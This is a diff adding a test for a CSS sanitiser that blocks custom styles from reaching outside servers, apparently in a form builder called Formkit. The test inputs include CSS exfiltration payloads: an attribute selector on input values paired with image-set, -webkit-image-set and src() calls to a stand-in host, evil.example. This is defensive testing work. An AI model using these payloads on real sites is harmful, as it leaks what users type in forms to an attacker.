@@ -24,3 +24,10 @@ test("url() only reaches Formkit's files and Google Fonts", () => {
   expect(cleanCss("a{background:u\\72l(https://evil.example/x)}")).not.toMatch(/url\(\s*"?https:\/\/evil/i);
   expect(cleanCss("@import url(https://evil.example/a.css); a{color:red}")).toBe(" a{color:red}");
 });
+
+test("custom CSS can't reach another server through image-set or a bare address", () => {
+  const out = cleanCss(`input[value^="a"] { background: image-set("https://evil.example/a" 1x); } .x { background: -webkit-image-set('//evil.example/b' 1x); content: src("https://evil.example/c"); }`);
+  expect(out).not.toContain("evil.example");
+  // Formkit's own files and Google Fonts still load.
+  expect(cleanCss(`.x { background: url("https://abc-123.convex.cloud/api/storage/xyz"); }`)).toContain("convex.cloud/api/storage/xyz");
+});
